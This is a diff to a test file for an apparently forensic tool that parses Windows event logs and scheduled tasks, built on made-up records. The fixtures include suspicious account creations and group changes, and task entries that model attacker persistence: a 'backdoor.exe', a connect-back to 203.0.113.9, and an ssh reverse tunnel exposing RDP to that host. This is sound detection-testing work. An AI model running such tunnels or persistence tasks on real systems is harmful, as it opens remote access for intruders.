@@ -33,9 +33,29 @@ const opened = [
 ];
 const realLinks = global.TRAWL_READ.links;
 global.TRAWL_READ.links = { read: (b, w) => (w && w.name === "test.lnk" ? { what: "made up", records: 1, events: opened.map(([p, d], i) => ({ t: T + 80 + i, kind: "opened", what: "Opened", who: "sam", path: p, detail: d, from: "test.lnk" })) } : realLinks.read(b, w)) };
-global.TRAWL_READ.logs = global.TRAWL_READ.evtx = { read: () => ({ what: "made up", records: 1, events: [
+global.TRAWL_READ.logs = global.TRAWL_READ.evtx = { read: () => ({ what: "made up", records: 1,
+  accounts: [{ sid: "S-1-5-21-1-2-3-1000", name: "defaultuser0", t: T + 200 }, { sid: "S-1-5-21-1-2-3-1300", name: "newacct", t: T + 300 }],
+  events: [
   ...sites.map((s, i) => ({ t: T + i, kind: "download", what: "Background transfer", who: "sam", path: "", host: s, detail: s, from: "Bits.evtx, event 59" })),
   ...made.map(([n, who, i]) => ({ t: T + i, kind: "account", what: "Account created", who, path: "", detail: `PC-7\\${n}, S-1-5-21-1-2-3-1001`, from: "Security.evtx, event 4720" })),
+  // ANONYMOUS LOGON within minutes of krbtgt vs an hour later, plus non-ANONYMOUS actor near krbtgt.
+  { t: T + 100, kind: "account", what: "Account created", who: "NT AUTHORITY\\ANONYMOUS LOGON", path: "", detail: "EXAMPLE\\krbtgt, S-1-5-21-9-8-7-502", from: "Security.evtx, event 4720" },
+  { t: T + 105, kind: "group", what: "Added to a group", who: "NT AUTHORITY\\ANONYMOUS LOGON", path: "", detail: "CN=krbtgt,CN=Users,DC=example,DC=test added to EXAMPLE\\Denied RODC", from: "Security.evtx, event 4728" },
+  { t: T + 110, kind: "account", what: "Account created", who: "EXAMPLE\\bob", path: "", detail: "EXAMPLE\\sneaky, S-1-5-21-9-8-7-1201", from: "Security.evtx, event 4720" },
+  { t: T + 3700, kind: "account", what: "Account created", who: "NT AUTHORITY\\ANONYMOUS LOGON", path: "", detail: "EXAMPLE\\late_anon, S-1-5-21-9-8-7-1202", from: "Security.evtx, event 4720" },
+  // defaultuser0 removal on install day vs 5 days later, plus enabled/admin and lookalike defaultuser01.
+  { t: T + 200, kind: "account", what: "Account deleted", who: "PC-7\\Admin", path: "", detail: "PC-7\\defaultuser0, S-1-5-21-1-2-3-1000", from: "Security.evtx, event 4726" },
+  { t: T + 200, kind: "group", what: "Removed from a group", who: "PC-7\\Admin", path: "", detail: "S-1-5-21-1-2-3-1000 removed from Builtin\\Users", from: "Security.evtx, event 4733" },
+  { t: T + 200, kind: "group", what: "Removed from a group", who: "PC-7\\Admin", path: "", detail: "S-1-5-21-1-2-3-1000 removed from PC-7\\None", from: "Security.evtx, event 4729" },
+  { t: T + 205, kind: "group", what: "Added to a group", who: "PC-7\\Admin", path: "", detail: "PC-7\\defaultuser0 added to Builtin\\Administrators", from: "Security.evtx, event 4732" },
+  { t: T + 206, kind: "account", what: "Account deleted", who: "PC-7\\Admin", path: "", detail: "PC-7\\defaultuser01, S-1-5-21-1-2-3-1099", from: "Security.evtx, event 4726" },
+  { t: T + 5 * 86400, kind: "account", what: "Account deleted", who: "PC-7\\Admin", path: "", detail: "PC-7\\defaultuser0, S-1-5-21-1-2-3-1002", from: "Security.evtx, event 4726" },
+  // Folding None and Users into Account created (keeping Administrators separate), vs standalone Users addition.
+  { t: T + 300, kind: "account", what: "Account created", who: "PC-7\\sam", path: "", detail: "PC-7\\newacct, S-1-5-21-1-2-3-1300", from: "Security.evtx, event 4720" },
+  { t: T + 301, kind: "group", what: "Added to a group", who: "PC-7\\sam", path: "", detail: "S-1-5-21-1-2-3-1300 added to PC-7\\None", from: "Security.evtx, event 4728" },
+  { t: T + 301, kind: "group", what: "Added to a group", who: "PC-7\\sam", path: "", detail: "S-1-5-21-1-2-3-1300 added to Builtin\\Users", from: "Security.evtx, event 4732" },
+  { t: T + 302, kind: "group", what: "Added to a group", who: "PC-7\\sam", path: "", detail: "S-1-5-21-1-2-3-1300 added to Builtin\\Administrators", from: "Security.evtx, event 4732" },
+  { t: T + 400, kind: "group", what: "Added to a group", who: "PC-7\\sam", path: "", detail: "PC-7\\existingacct added to Builtin\\Users", from: "Security.evtx, event 4732" },
   ...["a", "b", "c"].map((n, i) => ({ t: T + 50 + i, kind: "service-installed", what: "Service installed", who: "", path: `C:\\Windows\\System32\\${n}svc.exe`, detail: `Name ${n}`, from: "System.evtx, event 7045" }))] }) };
 const task = (exec, args = "") => `<?xml version="1.0"?>\n<Task version="1.2" xmlns="http://schemas.microsoft.com/windows/2004/02/mit/task"><RegistrationInfo><Date>2026-03-07T09:00:00</Date></RegistrationInfo><Actions><Exec><Command>${exec}</Command><Arguments>${args}</Arguments></Exec></Actions></Task>`;
 const tasks = { root: ["C:\\backdoor.exe"], intel: ["C:\\Intel\\svc.exe", "-connect 203.0.113.9"], ssh: ["C:\\Windows\\System32\\OpenSSH\\ssh.exe", "-N -R 4444:127.0.0.1:3389 u@203.0.113.9"], build: ["C:\\Program Files\\Build\\MSBuild.exe", "C:\\Windows\\debug\\x.xml"],
